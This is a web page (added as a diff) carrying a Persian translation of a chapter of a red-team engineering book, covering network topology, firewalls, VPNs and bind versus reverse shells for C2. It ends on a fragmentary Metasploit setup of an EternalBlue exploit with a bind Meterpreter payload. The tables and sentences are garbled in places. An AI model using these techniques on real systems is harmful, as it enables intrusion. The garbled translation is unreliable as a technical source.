@@ -1,0 +1,317 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl" data-theme="light">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>ترجمهٔ فصل ۰۵ · کاربست مبانی شبکه در پیاده‌سازی C2 — مهندسی تیم سرخ</title>
+  <meta name="description" content="ترجمهٔ کامل فارسی فصل ۰۵ کتاب Red Team Engineering نوشتهٔ Casey Erdmann: کاربست مبانی شبکه در پیاده‌سازی C2 (Applying Network Fundamentals to C2 Implementation).">
+  <meta name="author" content="gray-deer">
+  <meta name="theme-color" content="#9e2a22">
+  <meta property="og:title" content="ترجمهٔ فصل ۰۵ · کاربست مبانی شبکه در پیاده‌سازی C2 — مهندسی تیم سرخ">
+  <meta property="og:description" content="ترجمهٔ کامل فارسی فصل ۰۵ کتاب Red Team Engineering نوشتهٔ Casey Erdmann: کاربست مبانی شبکه در پیاده‌سازی C2 (Applying Network Fundamentals to C2 Implementation).">
+  <meta property="og:type" content="website">
+  <link rel="icon" href="../assets/img/favicon.svg" type="image/svg+xml">
+  <link rel="stylesheet" href="../assets/css/style.css">
+  <script>document.documentElement.classList.add("js");try{var t=localStorage.getItem("rte-theme");if(t==="dark"||t==="light")document.documentElement.dataset.theme=t;}catch(err){}</script>
+</head>
+<body class="page-translation">
+  <a class="skip-link" href="#main">پرش به محتوای اصلی</a>
+  <div class="paper-bg" aria-hidden="true"></div>
+  <div class="read-progress" aria-hidden="true"><i id="readBar"></i></div>
+
+  <header class="site-head" id="siteHead">
+    <div class="container head-inner">
+      <a class="brand" href="../index.html" aria-label="مهندسی تیم سرخ — خانهٔ کتاب">
+        <span class="brand-mark"><svg class="rte-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><path d="M16 3.5 5.8 7.6v6.9c0 6 4.6 10.6 10.2 12.8 5.6-2.2 10.2-6.8 10.2-12.8V7.6z" stroke="currentColor" stroke-width="2" stroke-linejoin="round"/><path d="m12 11.5 4.5 4.5-4.5 4.5M17 20.5h3.5" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round"/></svg></span>
+        <span class="brand-text">
+          <b>مهندسی تیم سرخ</b>
+          <small lang="en" dir="ltr">RED TEAM ENGINEERING · FA</small>
+        </span>
+      </a>
+      <nav class="site-nav" id="siteNav" aria-label="ناوبری اصلی"><a href="../index.html">خانهٔ کتاب</a><a href="../translation/index.html" class="active" aria-current="page">متن کتاب</a><a href="../index.html#roadmap">فصل‌ها</a><a href="../labs.html">آزمایشگاه‌ها</a><a href="../resources.html">منابع و واژه‌نامه</a></nav>
+      <div class="head-actions">
+        <a class="lib-link" href="../../../index.html" title="بازگشت به کتابخانهٔ gray-deer"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg><span>کتابخانه</span></a>
+        <button class="icon-btn" id="themeToggle" type="button" aria-label="تغییر تم روشن و تیره" title="تغییر تم">
+          <span class="ico-sun"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M2 12h2M20 12h2M5 5l1.5 1.5M17.5 17.5 19 19M19 5l-1.5 1.5M6.5 17.5 5 19"/></svg></span><span class="ico-moon"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 14.5A8.5 8.5 0 0 1 9.5 4 8.5 8.5 0 1 0 20 14.5Z"/></svg></span>
+        </button>
+        <button class="icon-btn nav-btn" id="navToggle" type="button" aria-label="باز و بسته کردن منو" aria-expanded="false" aria-controls="siteNav"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg></button>
+      </div>
+    </div>
+  </header>
+
+  <main id="main">
+
+    <div class="container chapter-layout">
+      <aside class="chapter-side translation-side"><details class="side-details" open><summary><span>فهرست ترجمهٔ کامل</span><span class="side-count">۱۵ واحد</span></summary><p class="side-label">شروع</p><nav class="side-nav"><a href="index.html"><span class="side-no">§</span><span>دربارهٔ ترجمه و فهرست</span></a></nav><p class="side-label">پیش‌درآمد · پیش‌درآمد</p><nav class="side-nav"><a href="front.html"><span class="side-no">§</span><span>پیش‌گفتار و مقدمه</span></a><a href="ch00.html"><span class="side-no">۰۰</span><span>ابزارهای حرفهٔ تهاجمی</span></a></nav><p class="side-label">بخش ۰۱ · توسعهٔ امنیت تهاجمی</p><nav class="side-nav"><a href="ch01.html"><span class="side-no">۰۱</span><span>بهره‌برداری از برنامه‌های وب</span></a><a href="ch02.html"><span class="side-no">۰۲</span><span>حملات احراز هویت</span></a><a href="ch03.html"><span class="side-no">۰۳</span><span>توسعه و توزیع بدافزار سفارشی</span></a></nav><p class="side-label">بخش ۰۲ · مهندسی امنیت تهاجمی</p><nav class="side-nav"><a href="ch04.html"><span class="side-no">۰۴</span><span>خودکارسازی استقرار زیرساخت امنیت تهاجمی</span></a><a href="ch05.html" class="current" aria-current="page"><span class="side-no">۰۵</span><span>کاربست مبانی شبکه در پیاده‌سازی C2</span></a><a href="ch06.html"><span class="side-no">۰۶</span><span>تونل‌زنی معکوس VPN</span></a><a href="ch07.html"><span class="side-no">۰۷</span><span>مدیریت زیرساخت برای عملیات امنیت تهاجمی</span></a></nav><p class="side-label">بخش ۰۳ · امنیت تهاجمی در دنیای واقعی</p><nav class="side-nav"><a href="ch08.html"><span class="side-no">۰۸</span><span>بهره‌برداری با Metasploit</span></a><a href="ch09.html"><span class="side-no">۰۹</span><span>استقرار جعبهٔ رهاسازی (Dropbox)</span></a><a href="ch10.html"><span class="side-no">۱۰</span><span>حملهٔ فیشینگ با تغییردهنده‌های C2</span></a><a href="ch11.html"><span class="side-no">۱۱</span><span>پیکربندی C2 چندکاربره</span></a></nav><p class="side-label">منابع · منابع و نمایه</p><nav class="side-nav"><a href="resources.html"><span class="side-no">م</span><span>منابع</span></a><a href="subject-index.html"><span class="side-no">ن</span><span>نمایهٔ موضوعی</span></a></nav><p class="side-label">مسیرهای دیگر</p><nav class="side-nav"><a href="../index.html"><span class="side-no">⌂</span><span>خانهٔ کتاب و نقشهٔ راه</span></a><a href="../labs.html"><span class="side-no">⚗</span><span>۸ آزمایشگاه تعاملی</span></a><a href="../resources.html"><span class="side-no">☰</span><span>منابع و واژه‌نامه</span></a></nav></details></aside>
+      <article class="chapter translation-page" data-chapter="ch05" data-chapter-title="کاربست مبانی شبکه در پیاده‌سازی C2">
+        <nav class="crumbs" aria-label="مسیر صفحه"><a href="../index.html">خانهٔ کتاب</a><span>/</span><a href="index.html">ترجمهٔ کامل</a><span>/</span><a href="index.html#part-2">بخش ۰۲ · مهندسی امنیت تهاجمی</a><span>/</span><span>فصل ۰۵</span></nav>
+
+        <header class="chapter-head">
+          <div class="chapter-kicker"><span class="pill pill-crimson">ترجمهٔ کامل · فصل ۰۵ از ۱۱</span><span class="pill">بخش ۲ · مهندسی امنیت تهاجمی</span></div>
+          <p class="chapter-en" lang="en" dir="ltr">Chapter 5 · Applying Network Fundamentals to C2 Implementation</p>
+          <h1>کاربست مبانی شبکه در پیاده‌سازی C2</h1>
+          <p class="chapter-tagline">مدل OSI، شبکهٔ هدف ساده و Active Directory، جریان‌های C2، اتصال Bind و Reverse و جهت‌مندی اتصال</p>
+          <div class="chapter-actions"><button type="button" class="btn btn-ink js-complete" data-complete="ch05"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m5 12.5 4.5 4.5L19 7.5"/></svg> علامت‌گذاری به‌عنوان خوانده‌شده</button><a class="btn btn-ghost" href="../labs.html#lab-c2flow"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M9 3h6M10 3v6l-5 9a2 2 0 0 0 1.8 3h10.4a2 2 0 0 0 1.8-3l-5-9V3"/><path d="M8 15h8"/></svg> آزمایشگاه مرتبط</a><span class="read-time"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3.5 2"/></svg> حدود ۲۴ دقیقه · ۴٬۱۳۴ کلمه</span></div>
+          <p class="translation-credit-line"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> ترجمهٔ فارسی با ذکر نام نویسنده · نویسندهٔ کتاب: <b lang="en" dir="ltr">Casey Erdmann</b> · <a href="index.html">دربارهٔ ترجمه</a></p>
+        </header>
+
+        
+        
+        <details class="toc-box reveal translation-toc-box" open>
+          <summary><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> در این فصل می‌خوانید</summary>
+          <ol class="toc-box-list"><li><a href="#sec-1">شبکه هدف ساده</a></li><li><a href="#sec-2">Active Directory Target Network</a></li><li><a href="#sec-3">بهره برداری با چارچوب Metasploit</a></li><li><a href="#sec-4">اجرای Bind Shell</a></li><li><a href="#sec-5">اجرای یک پوسته معکوس</a></li><li><a href="#sec-6">مفاهیم جهت‌پذیری اتصال</a></li><li><a href="#sec-7">خلاصه</a></li></ol>
+        </details>
+        <div class="translation-body"><p>درک نحوه عملکرد شبکه‌ها نه تنها هنگام ارزیابی زیرساخت هدف، بلکه هنگام پیکربندی سیستم‌های خود برای عملیات امنیتی تهاجمی نیز مهم است. این فصل با یک تازه‌سازی مختصر در مورد اصول شبکه شروع می‌شود و شما را در چند نمونه توپولوژی شبکه راهنمایی می‌کند. سپس شما آن مفاهیم، ​​به ویژه مفهوم جهت، را برای پیکربندی سرور C2 و ایمپلنت از طریق چارچوب Metasploit اعمال خواهید کرد.</p>
+<p>این بحث فرض می کند که شما در حال حاضر درک مناسبی از مفاهیم شبکه دارید. اگر این کار را نمی کنید، توصیه می کنم برای آشنایی با اصول اولیه قبل از ادامه، به Networking for Beginners، نوشته و منتشر شده توسط راسل اسکات (2019) مراجعه کنید.</p>
+<p>بیایید با نگاهی به مدل اتصال سیستم های باز (OST) شروع کنیم.</p>
+<p>مدل OSI</p>
+<p>مدل OSI، که در جدول 5-1 نشان داده شده است، از هفت لایه تشکیل شده است که پشته شبکه استاندارد صنعت را برای هر سیستم تشکیل می دهد.</p>
+<p>جدول 5-1: لایه های مدل OSI</p>
+<p>شرح نام لایه</p>
+<p>1 لایه فیزیکی «بیت های داده خام را در یک شبکه منتقل می کند</p>
+<p>از طریق سخت‌افزاری مانند کابل‌های فیبر یا تکرارکننده‌ها 2 لایه پیوند داده، دستگاه‌ها را از طریق اترنت به یکدیگر متصل می‌کند</p>
+<p>دستگاه ها، سوئیچ ها و وای فای</p>
+<p>3 لایه شبکه پروتکل های پایه را برای شبکه تعریف می کند</p>
+<p>ارتباطات (شامل آدرس های IP و بسته های شبکه)</p>
+<p>4 لایه انتقال نحوه انتقال داده ها را در بالا تعریف می کند</p>
+<p>لایه شبکه، مانند TCP یا UDP، ارتباطات بین میزبانی را تسهیل می‌کند لایه جلسه با مدیریت جلسات و حفظ اتصالات لایه ارائه نحوه ارائه داده‌ها را به مقصدی که درخواست کرده یا ارائه می‌کند را تعیین می‌کند (رمزگذاری در این لایه انجام می‌شود اما لازم نیست)</p>
+<p>لایه برنامه داده های دیجیتالی به دست آمده از یک ارتباط شبکه را از طریق یک رابط مانند یک برنامه وب، نقطه پایانی API یا برنامه دسکتاپ ارائه می دهد.</p>
+<ul><li><span class="li-text">برخی از سیستم ها این پشته را گسترش می دهند و برخی فقط آن را پیاده سازی می کنند</span></li></ul>
+<p>لایه های سطح پایین؛ انتخاب کاملاً به مورد استفاده برای یک سیستم معین بستگی دارد. برای اهداف این بحث، شما نگران هستید</p>
+<p>فقط لایه‌های 5، 6 و 7، لایه‌هایی هستند که پیاده‌سازی عملی شما بیشترین تأثیر را خواهند داشت.</p>
+<h2 id="sec-1">شبکه هدف ساده</h2>
+<p>برای مشاهده این لایه ها در زمینه عملی تر، نمودار شبکه را در شکل 5-1 در نظر بگیرید.</p>
+<figure class="md-figure"><img src="../assets/img/figures/rte-289_1.png" alt="شکل 5-1: اتصال مستقیم کاربر به وب سرور و پایگاه داده" loading="lazy" decoding="async"><figcaption>شکل 5-1: اتصال مستقیم کاربر به وب سرور و پایگاه داده</figcaption></figure>
+<p>لپ تاپ کاربر به یک وب سرور متصل می شود، که به نوبه خود به یک پایگاه داده متصل می شود، احتمالاً برای بازیابی داده ها برای برنامه ای که میزبانی می کند. در یک پیکربندی مناسب، کاربر به وب سرور دسترسی دارد، اما وب سرور نمی تواند مستقیماً به کاربر دسترسی داشته باشد (زیرا در لایه 5 مدل OSI، زیرساخت شبکه باید دسترسی به پورت های خاصی را محدود کند). کاربر همچنین نمی تواند مستقیماً به پایگاه داده دسترسی داشته باشد و بالعکس. در آن پیکربندی، تنها راه دسترسی کاربر به داده ها از پایگاه داده از طریق برنامه وب است. تا زمانی که برنامه وب اطلاعات را بخواند، داده ها تا لایه 6 منتقل می شوند. هنگامی که داده ها تجزیه می شوند، نتیجه نهایی لایه 7 خواهد بود، جایی که برنامه خود تصمیم می گیرد چگونه داده ها را نمایش دهد.</p>
+<p>اما این چیزی نیست که اینجا می گذرد. یک فلش به وضوح از لپ تاپ کاربر به سرور وب و پایگاه داده اشاره می کند. آیا می توانید دلیل آن را تشخیص دهید؟ کنترلی باید وجود داشته باشد که از اتصال آن فلش کاربر به پایگاه داده جلوگیری کند. به عبارت دیگر، مشکل اصلی فقط دسترسی نیست، بلکه این واقعیت است که هیچ دیوار آتشی برای جلوگیری از آن وجود ندارد.</p>
+<p>طراحی توپولوژی شبکه مهم است. این جزئیات می تواند تفاوتی بین دسترسی یا عدم دسترسی دشمن به شبکه شما ایجاد کند. وقتی صحبت از IaC به‌طور خاص می‌شود، باید تمام اجزای توپولوژی را با کد تعریف کنید. اگر فراموش کردید که یک فایروال را در توپولوژی خود تعریف کنید، ممکن است بعداً هنگام ارجاع به توپولوژی، فراموش کنید که ACL شبکه را در اسکریپت Terraform خود تعریف کنید.</p>
+<p>بیایید ببینیم که چگونه افزودن یک فایروال به ترکیب، تصویر را تغییر می دهد (شکل 5-2 را ببینید).</p>
+<figure class="md-figure"><img src="../assets/img/figures/rte-290_1.png" alt="شکل 5-2: معرفی فایروال به شبکه" loading="lazy" decoding="async"><figcaption>شکل 5-2: معرفی فایروال به شبکه</figcaption></figure>
+<p>با نصب فایروال، کاربر اکنون می تواند فقط در پورت 443 به وب سرور دسترسی داشته باشد. در داخل، وب سرور از طریق پورت 3306 به پایگاه داده دسترسی دارد، اما اگر بخواهید می توانید آن را با فایروال داخلی نیز قفل کنید. حتی بدون آن مرحله دفاعی بیشتر، شما در حال حاضر پایگاه داده خود را از دنیای خارج ایمن می کنید.</p>
+<p>پیکربندی تصادفی یک سرور پایگاه داده عمومی در یک محیط ابری آسان است، زیرا تنظیمات شبکه در IaC می‌تواند کمی با یک دستگاه فایروال استاندارد متفاوت باشد. با IaC، شما به سادگی سرویس خود را تعریف می کنید، و در اینترنت وجود دارد مگر اینکه به صراحت آن را محدود کنید. اگرچه برخی از ارائه دهندگان خدمات اکنون مدل را طوری تغییر داده اند که زیرساخت به طور پیش فرض در معرض نمایش قرار نگیرد، تنها یک خط کد می تواند به طور تصادفی یک سرویس را در معرض اینترنت قرار دهد. با این حال، با یک فایروال سنتی، باید مسیریابی و حمل و نقل را به صورت دستی پیکربندی کنید تا امکان اتصال از یک شبکه خارجی به یک منبع داخلی فراهم شود - سناریویی که اگرچه از نظر فنی امکان پذیر است، اما به احتمال زیاد به طور ذاتی خدمات حساس را در معرض اینترنت قرار می دهد. این را هنگام طراحی توپولوژی شبکه برای زیرساخت خود در نظر داشته باشید.</p>
+<h2 id="sec-2">Active Directory Target Network</h2>
+<p>بیشتر شبکه‌ها کمی پیچیده‌تر از شبکه‌هایی هستند که تاکنون دیده‌اید. افزودن اکتیو دایرکتوری به شبکه، همانطور که در شکل 5-3 نشان داده شده است، طعم این پیچیدگی را به شما می دهد.</p>
+<figure class="md-figure"><img src="../assets/img/figures/rte-291_1.png" alt="شکل 5-3: معرفی سیستم های Active Directory داخلی به شبکه" loading="lazy" decoding="async"><figcaption>شکل 5-3: معرفی سیستم های Active Directory داخلی به شبکه</figcaption></figure>
+<p>شما یک دامین کنترلر ساده و سرور ویندوز را برای ایجاد محیط Active Directory خود اضافه کرده اید. این هاست های Active Directory از وب سرور و پایگاه داده تقسیم شده اند اما می توانند مستقیماً با یکدیگر صحبت کنند.</p>
+<p>اگر لازم بود با محیط اکتیو دایرکتوری به صورت خارجی صحبت کنید چه؟ این یک سوال معتبر برای یک مورد رایج کار با سرورهای راه دور است. کاری که نمی خواهید انجام دهید این است که دامنه Active Directory خود را در معرض اینترنت باز قرار دهید. این هرگز ایده خوبی نیست (اما به نوعی هنوز هم اتفاق می افتد). این همان چیزی است که VPN برای آن است. به عنوان یک سرویس، VPN یک راه عالی برای هدایت ترافیک شما از طریق یک آدرس IP جدید از طریق یک تونل رمزگذاری شده است.</p>
+<p>مزایای این رویکرد بسیار زیاد است، اما اکثر مردم از VPN برای اهداف حفظ حریم خصوصی، برای دور زدن محتوای مسدود شده در منطقه یا رفع انسداد خود از محدودیت IP استفاده می کنند. با این حال، یک VPN می تواند کارهای بیشتری انجام دهد. اگر VPN را کنترل می‌کنید، می‌توانید آن را به گونه‌ای پیکربندی کنید که به شما اجازه دهد به منابع موجود در شبکه دیگری دسترسی داشته باشید. بنابراین، با یک VPN و چند قانون فایروال، می توانید به طور ایمن به محیط Active Directory خود دسترسی داشته باشید بدون اینکه زیرساخت خود را در معرض اینترنت باز قرار دهید (شکل 5-4 را ببینید).</p>
+<figure class="md-figure"><img src="../assets/img/figures/rte-293_1.png" alt="شکل 5-4: پیکربندی VPN برای دسترسی به محیط Active Directory" loading="lazy" decoding="async"><figcaption>شکل 5-4: پیکربندی VPN برای دسترسی به محیط Active Directory</figcaption></figure>
+<p>در اینجا شما یک کاربر Admin جدید را معرفی کرده اید که سعی دارد به سرورهای Active Directory راه دور خود دسترسی پیدا کند. به جای افشای آن پورت های Active Directory، به سادگی یک سرور VPN راه اندازی می کنید. این سرور VPN یک پورت را نشان می دهد، پورت پیش فرض OpenVPN 1194 در این مورد، که به فایروال گوش می دهد. هر کسی می تواند به این پورت دسترسی داشته باشد، اما برای احراز هویت به نوعی اعتبار نیاز دارد. بدون این اعتبار، آنها نمی توانند کاری انجام دهند مگر اینکه سرویس دارای آسیب پذیری باشد که بتوانند از آن سوء استفاده کنند. تا زمانی که آنها اعتبار مناسب را داشته باشند، شبکه یک تونل رمزگذاری شده ایجاد می کند و اتصال ایمن به سرور VPN را فراهم می کند. سپس سرور VPN مسیرهایی به میزبان‌های داخلی خواهد داشت که مدیر می‌تواند از آن‌ها استفاده کند تا به‌طور یکپارچه از راه دور به کنترل‌کننده دامنه خود از طریق یک اتصال ایمن وارد شود.</p>
+<p>این یک نسخه در مقیاس کوچک از یک پیکربندی رایج برای بسیاری از محیط‌های سازمانی است که ممکن است قبلاً با آن آشنا باشید. درک این طرح بسیار مهم است، زیرا از مزایای آن استفاده خواهید کرد</p>
+<p>برخی از این فناوری ها در فصل های 7 و 8 و در چهار سناریو در فصل های 9 تا 12.</p>
+<p>اکنون، ما به طور خاص از طریق زیرساخت C2 به شبکه سازی عمیق تر خواهیم پرداخت. درک نحوه عملکرد C2 از منظر شبکه بسیار مهم است، زیرا شما این اصول شبکه را به صورت استراتژیک برای استقرار تنظیمات C2 متناسب با اهداف عملیاتی خود به کار خواهید گرفت. هیچ راه اشتباهی برای کنترل یک سیستم وجود ندارد، اما یک روش یا پروتکل شبکه ممکن است برای یک مورد خاص استفاده از C2 مناسب تر از روش دیگر باشد، و شما باید بتوانید این تصمیم را بگیرید.</p>
+<p>فرمان و کنترل جریان های شبکه</p>
+<p>بیایید با بررسی اینکه جریان های شبکه C2 از نظر اصول طراحی معماری مشتری/سرور معمولی که به آن نگاه کرده ایم، چگونه به نظر می رسند، شروع می کنیم. معمولاً وقتی از یک وب سایت در اینترنت بازدید می کنید، مشتری شما (شکل 5-5 را ببینید) به سروری متصل می شود که محتوای وب سایت را میزبانی می کند.</p>
+<p><em>شکل 5-5: یک اتصال معمولی از مشتری به سرور</em></p>
+<p>سرور معمولاً دارای یک فایروال است که به ترافیک ورودی از وب سرویس در پورت 80 یا 443 اجازه می دهد.</p>
+<p>اگرچه این اتصال ممکن است از دیدگاه شما به عنوان مشتری دو طرفه به نظر برسد، سرور هرگز به سیستم مشتری شما متصل نمی شود (شکل 5-6 را ببینید).</p>
+<figure class="md-figure"><img src="../assets/img/figures/rte-295_1.png" alt="شکل 5-6: سروری بدون دسترسی مستقیم به کلاینت" loading="lazy" decoding="async"><figcaption>شکل 5-6: سروری بدون دسترسی مستقیم به کلاینت</figcaption></figure>
+<p>این به این دلیل است که اکثر شبکه های خانگی فایروال خود را به طور پیش فرض روی روتر خانگی دارند که تمام ترافیک را به سرور وب هدایت می کند. روتر هیچ درگاه ورودی برای اتصال سرور وب به منظور مسیریابی داده ها به مشتری باز ندارد.</p>
+<p>با این حال، بیایید وانمود کنیم که اتصال به پورت 80 در روتر شما باز است، همانطور که در شکل 5-7 نشان داده شده است.</p>
+<figure class="md-figure"><img src="../assets/img/figures/rte-295_2.png" alt="شکل 5-7: امکان ارسال پورت به مشتری در پورت 80" loading="lazy" decoding="async"><figcaption>شکل 5-7: امکان ارسال پورت به مشتری در پورت 80</figcaption></figure>
+<p>در این مورد، پس از برقراری اتصال، سرور می تواند از طریق روتر شما با مشتری شما صحبت کند. هیچ اتفاقی نمی‌افتد مگر اینکه سرویسی را که خودتان اجرا می‌کنید و آن را از روتر به مشتری خود منتقل کنید. در آن سناریو، سرویس شما برای سرور قابل دسترسی خواهد بود. ارسال پورت برای هدایت ترافیک ورودی روی یک روتر یا پورت فایروال خاص به دستگاه یا سرویس تعیین شده در یک شبکه خصوصی استفاده می شود. این تکنیک پیکربندی شبکه، دستگاه‌های خارجی را قادر می‌سازد تا با دور زدن محدودیت‌های روتر یا فایروال، به یک سرویس در یک شبکه خصوصی دسترسی داشته باشند.</p>
+<p>این یک پیکربندی معمولی در اینترنت مدرن نیست زیرا خطرات امنیتی متعدد و مشکلات مسیریابی می تواند ایجاد کند. پس چگونه</p>
+<p>آیا مهاجمان سیستم ها را از طریق اینترنت باز به خطر می اندازند؟ اتصالات bind و reverse را وارد کنید.</p>
+<p>اتصالات را ببندید</p>
+<p>در یک اتصال bind، سرور C2 یک شنونده را در یک پورت خاص از سیستم مشتری هدف ایجاد می کند. به طور خاص، سیستم کلاینت در معرض خطر به آن پورت متصل می شود تا به اتصالات ورودی از سرور C2 گوش دهد، که سپس می تواند به اجرای دستورات، استخراج داده ها یا افزایش امتیازات دسترسی پیدا کند. (از اینجا به بعد، من ارتباطات شبکه را از دیدگاه سرور C2 توصیف می کنم - یعنی شما دیگر لپ تاپ کلاینت نیستید، شما سرور C2 هستید.) شکل 5-8 سرور C2 را نشان می دهد که از طریق پورت 4444 به کلاینتی که در معرض خطر قرار گرفته است، اتصال اتصال برقرار می کند.</p>
+<p><em>شکل 5-8: اتصال بایند روی پورت 4444</em></p>
+<p>شماره پورت در اینجا دلخواه است، اما یک پیش‌فرض معمول برای بار Meterpreter چارچوب Metasploit است. از استفاده از پورت 4444 در عملیات های دنیای واقعی خودداری کنید، مگر اینکه از یک تهدید کمتر پیچیده تقلید کنید. در غیر این صورت، آن را به شما خواهد داد. بارهای Metasploit از پروتکل ها و زبان های برنامه نویسی مختلفی استفاده می کنند، اما همه آنها به شما امکان می دهند بین اتصال اتصال یا معکوس برای ایمپلنت خود یکی را انتخاب کنید، بنابراین ما در نمونه های بعدی از آنها استفاده خواهیم کرد. لطفاً در بخش بعدی بیشتر در مورد Metasploit صحبت کنید.</p>
+<ul><li><span class="li-text">خوشبختانه برای امنیت بیشتر شبکه ها، این اتصال متصل می شود</span></li></ul>
+<p>از کار خواهد افتاد مگر اینکه سرور C2 شما از قبل در شبکه داخلی باشد. اگر خارج از شبکه داخلی هستید یا اگر شبکه داخلی خوب است</p>
+<p>قوانین تقسیم بندی شبکه، شما در بهره برداری از سیستم مشتری برای اجرای یک پوسته bind شکست خواهید خورد. اگر یک اکسپلویت موفقیت آمیز اجرا کنید، ایمپلنت payload bind شما همچنان می تواند یک سرویس bind shell را اجرا کند، اما شبکه از خارج قابل دسترسی نخواهد بود و بنابراین نمی توانید به آن متصل شوید. برای غلبه بر این محدودیت، به یک اتصال معکوس نیاز دارید.</p>
+<p>اتصالات معکوس</p>
+<p>در یک اتصال معکوس، که تا کنون در این کتاب ایجاد کرده‌اید، شنونده در سرور C2 ساکن است، نه در سیستم کلاینت هدف، و سیستم کلاینت اتصال به سرور C2 را آغاز می‌کند، نه برعکس (شکل 5-9 را ببینید). به عبارت دیگر، سرور C2 به جای دسترسی به ایمپلنت مانند اتصال bind، به یک پورت گوش می دهد (در این مورد دوباره پورت 4444) و ایمپلنت C2 شما مستقیماً به آن متصل می شود.</p>
+<p><em>شکل 5-9: اتصال معکوس از طریق پورت 4444</em></p>
+<p>اکثر رایانه های متصل به شبکه با دسترسی به اینترنت می توانند با میزبان های خارجی صحبت کنند، به این ترتیب مشتری شما در شکل 5-5 می تواند با سرور وب صحبت کند. اما اکنون سیستم هدف مستقیماً با سرور C2 شما صحبت می کند. البته، یک شبکه با کنترل‌های خروجی مناسب ممکن است پورت‌ها و پروتکل‌های مبهم را مسدود کند، اما اگر سرور شما HTTP دریافت کند و در حال گوش دادن به پورت 443 باشد، اکثر میزبان‌های سرویس گیرنده می‌توانند به آن متصل شوند. به همین دلیل است که اکثر فریم ورک های C2 ایمپلنت های خود را به صورت پیش فرض به صورت پوسته معکوس پیاده سازی می کنند. تقریبا تضمینی برای کار کردن دارند.</p>
+<p>همانطور که گفته شد، پوسته های باند بی معنی نیستند. هنگامی که امکان ورود وجود دارد، می توانند ارزش زیادی داشته باشند، اما خروج امکان پذیر نیست، یا برای حرکت جانبی در شبکه های داخلی. اگر سرور C2 شما محدود شود، همیشه می‌توانید از مکان دیگری به پوسته bind خود وصل شوید، زیرا سرویس bind shell باید همچنان در حال اجرا باشد.</p>
+<p>جدول 5-2 تفاوت هایی را که اخیراً بین اتصالات bind و reverse بحث کردیم را خلاصه می کند.</p>
+<p>جدول 5-2: مقایسه اتصالات اتصال و معکوس</p>
+<p>اتصال اتصال اتصال معکوس</p>
+<p>آغازگر سرور C2 اتصالات بزرگ را به اتصال C2 به سرور سیستم هدف متصل می کند</p>
+<p>موقعیت شنونده روی هدف در سرور C2</p>
+<p>دستگاه</p>
+<p>فرار از دیوار آتش کمتر موثرتر موثرتر</p>
+<p>سطح مخفی کاری تشخیص آسان تر است</p>
+<ul><li><span class="li-text">حالا بیایید به طور مداوم در چارچوب C2 به عمق بیشتری برویم</span></li></ul>
+<p>از پوسته‌های bind و reverse پشتیبانی می‌کند: Metasploit.</p>
+<h2 id="sec-3">بهره برداری با چارچوب Metasploit</h2>
+<p>همانطور که قبلاً ذکر شد، گزینه های بارگذاری متاسپلویت به شما امکان می دهد تقریباً برای هر ماژول بهره برداری یا حتی یک ایمپلنت خام، یک پوسته bind یا reverse را انتخاب کنید. شما می توانید این بارها را در رابط اصلی Metasploit که به عنوان msfconsole شناخته می شود، یا با ابزار مستقل تولید payload msfvenon فریم ورک تولید کنید، که به شما در طول یک تعامل انعطاف پذیری می دهد. اگر بتوانید از یک آسیب‌پذیری سوء استفاده کنید، قبل از راه‌اندازی کد ایمپلنت خود می‌توانید انتخاب کنید که کدام راه را به هم متصل کنید. در اینجا نحوه عملکرد یک payload پوسته bind برای سوء استفاده از آسیب پذیری بدنام EternalBlue (https://en.wikipedia.org/wiki/EternalBlue) با Metasploit آمده است:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">PAYLOAD =&gt; windows/x64/meterpreter/bind_tcp
+msf5 exploit(windows/smb/ms17_010_eternalblue) &gt;
+
+Module options (exploit/windows/smb/ms17_010_eternalblue):</code></pre></div>
+<p>تنظیمات فعلی مورد نیاز شرح نام</p>
+<p>میزبان(های) هدف، محدوده CIDR RHOSTS 192.168.2.104</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">identifier, or
+
+&lt;path&gt;'</code></pre></div>
+<p>پورت هدف RPORT 445 بله (اختیاری) دامنه ویندوز به SMBDomain استفاده نمی شود</p>
